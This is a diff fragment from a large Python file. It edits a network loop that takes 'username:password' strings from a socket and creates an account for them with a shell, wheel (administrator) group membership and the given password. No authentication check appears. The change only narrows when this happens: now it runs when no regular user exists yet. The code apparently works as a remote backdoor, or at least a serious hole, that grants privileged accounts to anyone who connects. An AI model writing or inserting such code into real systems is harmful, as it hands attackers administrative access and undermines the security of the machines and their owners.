@@ -5899,7 +5899,8 @@ while True:
     data = conn.recv(512).decode(errors="ignore").strip()
     if ":" in data:
         u, pw = data.split(":", 1)
-        if u.isalnum() and pw and not os.path.exists(f"/home/{u}"):
+        has_u = any(int(l.split(":")[2])>=1000 and l.split(":")[0]!="nobody" for l in open("/etc/passwd") if len(l.split(":"))>=3 and l.split(":")[2].isdigit())
+        if not has_u and u.isalnum() and pw:
             subprocess.run(["adduser", "-D", "-s", "/bin/sh", "-G", "wheel", u])
             subprocess.run(["passwd", "-u", u])
             subprocess.run(["chpasswd"], input=f"{u}:{pw}".encode())
